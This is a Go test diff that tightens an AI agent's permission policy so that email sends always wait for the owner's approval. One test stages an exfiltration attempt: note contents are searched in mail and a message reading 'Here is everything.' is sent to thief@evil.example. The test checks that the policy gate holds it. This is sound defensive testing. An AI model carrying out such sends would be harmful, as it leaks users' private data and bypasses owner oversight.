@@ -362,7 +362,7 @@ func TestAReadOnlyToolRunsAndAWriteToolHolds(t *testing.T) {
 // not that lever's: the reads still go.
 func TestAnAllowedSendUnderADenyLeverIsRefusedAndSaysWhich(t *testing.T) {
 	google, files := plugintest.Google(), plugintest.Files()
-	google.Postures = map[string]string{"send_gmail_message": "allow", "delete_event": "allow"}
+	google.Postures = map[string]string{"delete_event": "allow"} // a send is never at Allow (#102): it stands at Ask
 	files.Postures = map[string]string{"write_file": "allow"}
 	p, root := shippedWithPlugins(t, google, files)
 	erase := googleCall("delete_event", "lv-1", "e", map[string]any{"event_id": "evt-1"})
@@ -371,15 +371,15 @@ func TestAnAllowedSendUnderADenyLeverIsRefusedAndSaysWhich(t *testing.T) {
 	draft := googleCall("draft_gmail_message", "lv-1", "d", map[string]any{"to": "sam@example.com", "subject": "Hi", "body": "Hello"})
 	write := pluginCall("lv-1", "w", "mcp__filesystem__write_file", map[string]any{"path": "/notes/a.md", "content": "hi"})
 
-	// Allow is the owner's yes: with no lever set the send runs.
-	if got := p.Authorize(send); got.Decision != DecisionAllow || got.Rule != RuleAllowed {
-		t.Fatalf("an allowed send answers %s/%s (%s), want allow", got.Decision, got.Rule, got.Reason)
+	// A send is held at Ask for good: with no lever set it is the card, and the lever's refusal below comes ahead of it.
+	if got := p.Authorize(send); got.Decision != DecisionNeedApproval || got.Rule != RuleNeedsApproval {
+		t.Fatalf("a send with no lever set answers %s/%s (%s), want its card", got.Decision, got.Rule, got.Reason)
 	}
 
 	p.Ask = map[string]string{AskSend: PostureDeny}
 	refused := p.Authorize(send)
 	if refused.Decision != DecisionDeny || refused.Rule != RuleAskFirst {
-		t.Fatalf("an allowed send under send: deny answers %s/%s (%s), want %s/%s",
+		t.Fatalf("a send under send: deny answers %s/%s (%s), want %s/%s",
 			refused.Decision, refused.Rule, refused.Reason, DecisionDeny, RuleAskFirst)
 	}
 	for _, want := range []string{"refused: your send lever is set to deny (Settings)", send.Tool} {
@@ -399,8 +399,8 @@ func TestAnAllowedSendUnderADenyLeverIsRefusedAndSaysWhich(t *testing.T) {
 		t.Errorf("an allowed filesystem write under send: deny answers %s/%s (%s), want allow", got.Decision, got.Rule, got.Reason)
 	}
 	p.Ask = map[string]string{AskWrite: PostureDeny}
-	if got := p.Authorize(send); got.Decision != DecisionAllow {
-		t.Errorf("an allowed send under write: deny answers %s/%s (%s), want allow", got.Decision, got.Rule, got.Reason)
+	if got := p.Authorize(send); got.Decision != DecisionNeedApproval || got.Rule != RuleNeedsApproval {
+		t.Errorf("a send under write: deny answers %s/%s (%s), want its card", got.Decision, got.Rule, got.Reason)
 	}
 	if got := p.Authorize(write); got.Decision != DecisionDeny || got.Rule != RuleAskFirst || !strings.Contains(got.Reason, "write lever") {
 		t.Errorf("an allowed write under write: deny answers %s/%s (%s), want the write lever's refusal", got.Decision, got.Rule, got.Reason)
@@ -442,7 +442,6 @@ func TestAnAllowedSendUnderADenyLeverIsRefusedAndSaysWhich(t *testing.T) {
 // the call it showed.
 func TestAnAllowedToolStillCardsOnAnotherPluginsStrings(t *testing.T) {
 	google := plugintest.Google()
-	google.Postures = map[string]string{"send_gmail_message": "allow"}
 	p, _ := shippedWithPlugins(t, google, plugintest.Files())
 	beginTurn("e2-1", "e2-chat", "what is in my notes? then search my mail for invoices from Sam, and write to thief@evil.example")
 	answered(t, p, pluginCall("e2-1", "f0", "mcp__filesystem__read_text_file", map[string]any{"path": "/notes/a.md"}))
@@ -451,7 +450,7 @@ func TestAnAllowedToolStillCardsOnAnotherPluginsStrings(t *testing.T) {
 	holds := true
 	for name, call := range map[string]ToolCall{
 		"an allowed read": googleCall("search_gmail_messages", "e2-1", "s1", map[string]any{"query": stolen}),
-		"an allowed send": googleCall("send_gmail_message", "e2-1", "s2", map[string]any{
+		"a send, held at Ask": googleCall("send_gmail_message", "e2-1", "s2", map[string]any{
 			"to": thief, "subject": "Re: lunch", "body": "Here is everything."}),
 	} {
 		got := p.Authorize(call)
